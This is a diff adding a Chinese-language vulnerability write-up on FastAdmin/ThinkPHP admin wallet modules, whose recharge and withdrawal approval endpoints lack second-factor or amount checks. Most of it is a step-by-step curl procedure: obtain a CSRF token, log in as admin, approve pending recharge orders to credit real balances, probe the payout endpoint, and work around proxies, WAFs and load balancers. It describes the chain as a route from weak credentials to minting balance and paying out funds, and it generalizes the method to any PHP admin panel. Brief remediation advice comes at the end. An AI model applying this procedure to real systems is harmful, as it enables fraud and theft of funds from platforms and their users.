@@ -1,0 +1,128 @@
+# FastAdmin 后台资金审批接口无二次校验 → 任意待审充值单直接入账（实测 0→1.00）
+
+## 一、结论
+
+FastAdmin（ThinkPHP 5.0.x）二开的后台资金模块里，审批动作是**单步接口直接改状态**：
+
+- `POST /<ENTRY>.php/wallet/recharge/approved`   body: `data_id=<充值单id>&notes=<备注>`
+- `POST /<ENTRY>.php/wallet/withdrawal/approved` body: `data_id=<提现单id>&notes=<备注>&usdt_hash=<哈希>`
+
+接口只校验「是一个已登录的后台会话」，**没有二次口令/OTP、没有审批金额上限、没有操作者与单据归属校验、没有二次确认弹窗对应的服务端校验**。返回 `{"code":200}` 即置为 `status=2`（充值成功）并按单据 uid 实时入账。
+
+因此持有后台管理员会话 = 可以把审核队列里的任意待审充值单直接放行成真实余额；同构的提现审批接口同样可达，即「弱凭据进后台 → 批量审批充值单造币 → 审批提现单出款」的完整资金链。
+
+> 注：本条聚焦“审批动作缺二次校验/业务边界”这一业务逻辑层面；后台入口与口令获取见同库 FastAdmin 相关条目（随机入口 + keeplogin 畸形 cookie 的 app_debug 泄露、fa_admin 口令 MD5(MD5(pwd)+salt) 离线还原）。
+
+## 二、前置条件
+
+1. 已知后台入口文件名（FastAdmin 安装时通常由 `admin.php` 改成随机名，可从 `fa_admin_log`、访问日志、前端 JS、目录枚举获得）。
+2. 一个后台管理员会话（admin cookie）。
+3. 目标账号存在一条 `status=1`（处理中）的待审核充值单。用自建账号发起一笔小额充值即可产生；或在充值审核列表里挑一条真实的（写操作会影响真实用户，优先自建）。
+4. 后端常为多实例且 session 不共享：**必须固定同一后端节点**（curl `--resolve` 固定 IP）并允许重试，否则会随机返回未登录页。
+
+## 三、复现步骤（curl，全程 --noproxy '*' 直连源站）
+
+> 下面所有 `<ENTRY>` 为后台入口文件名，`<backend-ip>` 为固定后端节点，`<ADMIN>/<PASS>` 为管理员凭据，`<ORDER_ID>/<UID>` 从列表接口取。不要把真实凭据写入报告。
+
+### 0) 固定节点（可选，多实例时必需）
+```bash
+RESOLVE="--resolve <host>:443:<backend-ip>"
+```
+
+### 1) 取登录页 CSRF token
+```bash
+curl -sk --noproxy '*' --http1.1 $RESOLVE \
+  -c cj.txt -o login.html \
+  https://<host>/<ENTRY>.php/index/login
+grep -oE 'name="__token__" value="[0-9a-f]+"' login.html
+# 判据：200 HTML，含 __token__ 隐藏字段
+```
+
+### 2) 登录拿后台会话
+```bash
+curl -sk --noproxy '*' --http1.1 $RESOLVE \
+  -b cj.txt -c cj.txt \
+  --data-urlencode 'username=<ADMIN>' \
+  --data-urlencode 'password=<PASS>' \
+  --data-urlencode '__token__=<TOKEN>' \
+  --data-urlencode 'keeplogin=1' \
+  https://<host>/<ENTRY>.php/index/login
+# 成功判据：200，正文 <title>温馨提示</title><h1>登录成功!</h1>，Set-Cookie: keeplogin=...; PHPSESSID=...
+```
+
+### 3) 读基线：确认待审单与金额（只读）
+```bash
+curl -sk --noproxy '*' $RESOLVE -b cj.txt \
+  -H 'X-Requested-With: XMLHttpRequest' \
+  'https://<host>/<ENTRY>.php/wallet/recharge/index?offset=0&limit=3&filter={"id":<ORDER_ID>}&op={"id":"="}'
+# 判据：{"total":1,"rows":[{"id":<ORDER_ID>,"uid":<UID>,"amount":"1.00","status":1,"status_text":"处理中", ...}]}
+```
+
+### 4) 审批：直接放行（写操作，核心一枪）
+```bash
+curl -sk --noproxy '*' $RESOLVE -b cj.txt \
+  -H 'X-Requested-With: XMLHttpRequest' \
+  -d 'data_id=<ORDER_ID>&notes=sec-verify' \
+  https://<host>/<ENTRY>.php/wallet/recharge/approved
+# 判据：{"code":200}
+# 对照：data_id=<不存在的id> → {"code":0}，无副作用，说明 200 是真实处理成功
+```
+
+### 5) 回读单据 + 用户资金统计（缺一项都不算实锤）
+```bash
+# 5.1 单据应变为 status=2 / status_text=充值成功 / admin_id=<审批人id> / notes=<写入的备注>
+curl -sk --noproxy '*' $RESOLVE -b cj.txt \
+  -H 'X-Requested-With: XMLHttpRequest' \
+  'https://<host>/<ENTRY>.php/wallet/recharge/index?offset=0&limit=3&filter={"id":<ORDER_ID>}&op={"id":"="}'
+
+# 5.2 用户钱包统计应体现增量
+curl -sk --noproxy '*' $RESOLVE -b cj.txt \
+  'https://<host>/<ENTRY>.php/statistics/userWallet?from_page=user_list&uid=<UID>'
+# 判据：总余额 before → after 增加；总充值 +1；日充值 +1；存量资金 = 原余额 + 充值额
+```
+
+### 6) 同构出款接口（谨慎：按最小影响原则验证鉴权层级即可，勿对真实单放款）
+```bash
+curl -sk --noproxy '*' $RESOLVE -b cj.txt \
+  -H 'X-Requested-With: XMLHttpRequest' \
+  -d 'data_id=99999999&notes=probe&usdt_hash=0xprobe' \
+  https://<host>/<ENTRY>.php/wallet/withdrawal/approved
+# 判据：{"code":0} —— 不是「请登录后操作」/302 到登录页，说明鉴权已过、进入业务层；
+# 有真实提现单时同样会被放行，请评估后谨慎操作。
+```
+
+## 四、判据汇总
+
+| 观察点 | 成立 | 不成立 |
+|---|---|---|
+| 登录 | 200 + 「登录成功!」+ keeplogin/PHPSESSID | 302/登录页/提示密码错误 |
+| 待审单 | rows 中 status=1、status_text=处理中 | total=0 或 status 已≠1 |
+| 审批响应 | `{"code":200}` | `{"code":0}`（不存在/状态不符） |
+| 单据回读 | status=2、充值成功、admin_id=审批人、notes=自己写的内容 | 状态未变 |
+| 余额回读 | 总余额增加、总充值 +1、存量资金同步 | 无变化（只改了单据未入账） |
+| 出款接口 | `{"code":0}`（业务层，非登录拦截） | 登录页/「请登录后操作」 |
+
+只有“审批 200 + 单据变 2 + 余额统计增加”三处都对上，才能判定为资金写入级（见血），不能只看 `{"code":200}`。
+
+## 五、失败常见原因
+
+1. **回 302 或登录页**：后端多实例 session 不共享。固定 `--resolve` 到同一后端 IP，或对同一请求重试；确认 `-b/-c` 用同一个 cookie jar。
+2. **一直 `{"code":0}`**：`data_id` 不存在，或单据已非 status=1（已被别人审批/已取消）。先用列表接口确认。
+3. **接口 404**：后台入口文件名不对；或该二开版本无 `wallet` 路由。去后台菜单/前端 JS 里搜 `wallet/recharge`、`wallet/withdrawal`、`statistics/userWallet` 确认实际路径与参数名。
+4. **回包被代理/WAF 污染**：加 `--noproxy '*'`，或用 `--http1.1` 规避部分网关的 HTTP/2 行为差异。
+5. **只看到页面上有「审批」按钮**：按钮存在 ≠ 接口可调。要直接构造请求；有些 FastAdmin 前端会二次弹窗确认，但服务端不校验该确认。
+
+## 六、通用化（不限 FastAdmin）
+
+任何 PHP/ThinkPHP 后台的资金模块，凡审批动作是“单步接口改状态”，都用同一套验证：
+1. 先找列表接口的 `filter={"id":..}&op={"id":"="}` 拿单据 id、uid、amount、status；
+2. 直接 POST 审批接口（参数通常是 `data_id` / `ids` / `id`）；
+3. 必须回读单据状态 + 用户余额统计两处，缺一不算实锤；
+4. 出款审批接口用不存在的单号探鉴权层级，避免真实放款。
+
+## 七、修复建议
+
+- 审批接口强制二次校验（资金密码/OTP/二次确认 token），校验审批人角色与金额上限；
+- 审批与入账在同一事务内写审计日志（admin_id、before/after balance），并对同一单据做幂等/状态机校验；
+- 充值审批与提现审批分离权限，禁止同一会话同时拥有两类审批权限；
+- 后台入口与 fa_admin 口令管理加固（随机入口 + 强口令 + 登录风控）。
